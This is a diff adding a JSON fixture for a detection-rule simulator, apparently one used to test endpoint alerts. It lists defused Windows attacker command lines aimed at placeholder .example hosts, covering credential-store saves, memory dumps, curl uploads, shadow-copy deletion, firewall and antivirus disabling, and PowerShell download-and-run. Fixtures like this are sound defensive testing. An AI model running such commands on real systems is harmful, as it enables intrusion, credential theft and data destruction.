@@ -1,0 +1,212 @@
+{
+  "description": "The command lines of simulate.ps1's triggers for the rules that read one (SPEC-040 §Data contracts §6). They are data: `arguments` follows the name of `program`, which `parent` starts, or the simulator when it is null. Nothing a line names is done. Where the program is named like a tool, it is a copy of hostname.exe, which prints an error whatever its arguments are; powershell.exe and cmd.exe are Windows' own, told to end or to skip the rest before they read it. `nothing` says what would happen if the tool that a line is written for read it. `also` names the older rules the same trigger raises. Computers are under .example, which no name server resolves, and the files, accounts, tasks and services do not exist.",
+  "lines": [
+    {
+      "trigger": "account_added_to_administrators",
+      "rule": "rule.account_added_to_administrators",
+      "program": "net.exe",
+      "parent": null,
+      "arguments": "localgroup Administrators cg-lab-none /add",
+      "nothing": "no account has the name, and net refuses to add one that does not exist",
+      "also": []
+    },
+    {
+      "trigger": "account_created_from_command_line",
+      "rule": "rule.account_created_from_command_line",
+      "program": "dsadd.exe",
+      "parent": null,
+      "arguments": "user CN=cg-lab-none,DC=none,DC=example -s pc-none.example",
+      "nothing": "the domain controller it names does not exist",
+      "also": []
+    },
+    {
+      "trigger": "admin_share_used",
+      "rule": "rule.admin_share_used",
+      "program": "robocopy.exe",
+      "parent": null,
+      "arguments": "C:\\cg-lab-none \\\\pc-none.example\\C$\\cg-lab-none none.txt",
+      "nothing": "neither the folder it copies from nor the computer exists",
+      "also": []
+    },
+    {
+      "trigger": "antivirus_exclusion_added",
+      "rule": "rule.antivirus_exclusion_added",
+      "program": "cmd.exe",
+      "parent": null,
+      "arguments": "/d /c rem Add-MpPreference -ExclusionPath C:\\cg-lab-none",
+      "nothing": "rem is cmd's word for a remark: it skips the rest of the line and ends",
+      "also": []
+    },
+    {
+      "trigger": "antivirus_turned_off",
+      "rule": "rule.antivirus_turned_off",
+      "program": "sc.exe",
+      "parent": null,
+      "arguments": "stop WdBoot",
+      "nothing": "Defender's driver for the start of Windows is stopped already once Windows runs, and sc answers so",
+      "also": []
+    },
+    {
+      "trigger": "autostart_registry_value_set",
+      "rule": "rule.autostart_registry_value_set",
+      "program": "reg.exe",
+      "parent": null,
+      "arguments": "add \"\\\\pc-none.example\\HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\" /v CG-Lab-None /d C:\\cg-lab-none\\none.exe",
+      "nothing": "the computer whose registry it names does not exist",
+      "also": []
+    },
+    {
+      "trigger": "command_run_on_another_computer",
+      "rule": "rule.command_run_on_another_computer",
+      "program": "winrs.exe",
+      "parent": null,
+      "arguments": "-r:pc-none.example hostname",
+      "nothing": "the computer does not exist, and the command would only print its name",
+      "also": []
+    },
+    {
+      "trigger": "credential_memory_dump_command",
+      "rule": "rule.credential_memory_dump_command",
+      "program": "rdrleakdiag.exe",
+      "parent": null,
+      "arguments": "/p 0 /o C:\\cg-lab-none /fullmemdmp /snap",
+      "nothing": "process 0 is the system's idle time, which no program can open, and the folder does not exist",
+      "also": []
+    },
+    {
+      "trigger": "credential_store_copied",
+      "rule": "rule.credential_store_copied",
+      "program": "reg.exe",
+      "parent": null,
+      "arguments": "save \\\\pc-none.example\\HKLM\\SAM C:\\cg-lab-none\\none.hiv",
+      "nothing": "neither the computer whose registry it names nor the folder exists",
+      "also": []
+    },
+    {
+      "trigger": "data_sent_from_command_line",
+      "rule": "rule.data_sent_from_command_line",
+      "program": "curl.exe",
+      "parent": null,
+      "arguments": "-T C:\\cg-lab-none\\none.txt http://files.example/",
+      "nothing": "neither the file nor the server exists",
+      "also": []
+    },
+    {
+      "trigger": "event_logs_cleared_or_disabled",
+      "rule": "rule.event_logs_cleared_or_disabled",
+      "program": "wevtutil.exe",
+      "parent": null,
+      "arguments": "cl CG-Lab-None/Operational /r:pc-none.example",
+      "nothing": "neither the log nor the computer exists",
+      "also": []
+    },
+    {
+      "trigger": "firewall_turned_off",
+      "rule": "rule.firewall_turned_off",
+      "program": "netsh.exe",
+      "parent": null,
+      "arguments": "-r pc-none.example advfirewall set allprofiles state off",
+      "nothing": "the computer whose firewall it names does not exist",
+      "also": []
+    },
+    {
+      "trigger": "pasted_command_from_explorer",
+      "rule": "rule.pasted_command_from_explorer",
+      "program": "powershell.exe",
+      "parent": "explorer.exe",
+      "arguments": "-NoProfile -NonInteractive -Command exit 0; iex http://files.example/cg-lab-none",
+      "nothing": "PowerShell ends at exit 0; what follows would run an address as if it were a command's name",
+      "also": []
+    },
+    {
+      "trigger": "powershell_downloads_and_runs",
+      "rule": "rule.powershell_downloads_and_runs",
+      "program": "powershell.exe",
+      "parent": null,
+      "arguments": "-NoProfile -NonInteractive -Command \"exit 0; iex (iwr http://files.example/cg-lab-none.txt)\"",
+      "nothing": "PowerShell ends at exit 0; the server that follows does not exist",
+      "also": []
+    },
+    {
+      "trigger": "powershell_encoded_command",
+      "rule": "rule.powershell_encoded_command",
+      "program": "powershell.exe",
+      "parent": null,
+      "arguments": "-NoProfile -NonInteractive -EncodedCommand ZQB4AGkAdAAgADAA",
+      "nothing": "the encoded text is exit 0 and no more",
+      "also": []
+    },
+    {
+      "trigger": "powershell_hidden_window",
+      "rule": "rule.powershell_hidden_window",
+      "program": "powershell.exe",
+      "parent": null,
+      "arguments": "-NoProfile -NonInteractive -WindowStyle Hidden -ExecutionPolicy Bypass -Command \"exit 0\"",
+      "nothing": "the text is exit 0 and no more; the policy and the window are this one process's",
+      "also": []
+    },
+    {
+      "trigger": "powershell_runs_decoded_text",
+      "rule": "rule.powershell_runs_decoded_text",
+      "program": "powershell.exe",
+      "parent": null,
+      "arguments": "-NoProfile -NonInteractive -Command \"exit 0; iex ([Text.Encoding]::Unicode.GetString([Convert]::FromBase64String('ZQB4AGkAdAAgADAA')))\"",
+      "nothing": "PowerShell ends at exit 0, and the text it would decode is exit 0 too",
+      "also": []
+    },
+    {
+      "trigger": "recovery_deleted_or_disabled",
+      "rule": "rule.recovery_deleted_or_disabled",
+      "program": "vssadmin.exe",
+      "parent": null,
+      "arguments": "delete shadows /shadow={00000000-0000-0000-0000-000000000000} /quiet",
+      "nothing": "no shadow copy has that identifier",
+      "also": ["rule.backup_destruction_binary_from_script_parent"]
+    },
+    {
+      "trigger": "scheduled_task_runs_script",
+      "rule": "rule.scheduled_task_runs_script",
+      "program": "schtasks.exe",
+      "parent": null,
+      "arguments": "/create /tn CG-Lab-None /tr \"powershell.exe -File C:\\cg-lab-none\\none.ps1\" /sc never",
+      "nothing": "never is no schedule that schtasks takes, so it refuses the line",
+      "also": []
+    },
+    {
+      "trigger": "service_runs_shell_or_user_file",
+      "rule": "rule.service_runs_shell_or_user_file",
+      "program": "sc.exe",
+      "parent": null,
+      "arguments": "config CG-Lab-None binPath= \"cmd.exe /c exit 0\"",
+      "nothing": "no service has the name, and config changes only one that exists",
+      "also": []
+    },
+    {
+      "trigger": "signed_tool_runs_remote_content",
+      "rule": "rule.signed_tool_runs_remote_content",
+      "program": "msiexec.exe",
+      "parent": null,
+      "arguments": "/i http://files.example/cg-lab-none.msi /qn",
+      "nothing": "the server of the package does not exist",
+      "also": []
+    },
+    {
+      "trigger": "tunnel_opened_from_command_line",
+      "rule": "rule.tunnel_opened_from_command_line",
+      "program": "ssh.exe",
+      "parent": null,
+      "arguments": "-N -L 8080:127.0.0.1:80 pc-none.example",
+      "nothing": "the server does not exist, and ssh opens the port only once it is connected",
+      "also": []
+    },
+    {
+      "trigger": "windows_tool_downloads_file",
+      "rule": "rule.windows_tool_downloads_file",
+      "program": "certutil.exe",
+      "parent": null,
+      "arguments": "-urlcache -split -f http://files.example/cg-lab-none.zip C:\\cg-lab-none\\none.zip",
+      "nothing": "neither the server nor the folder exists",
+      "also": []
+    }
+  ]
+}
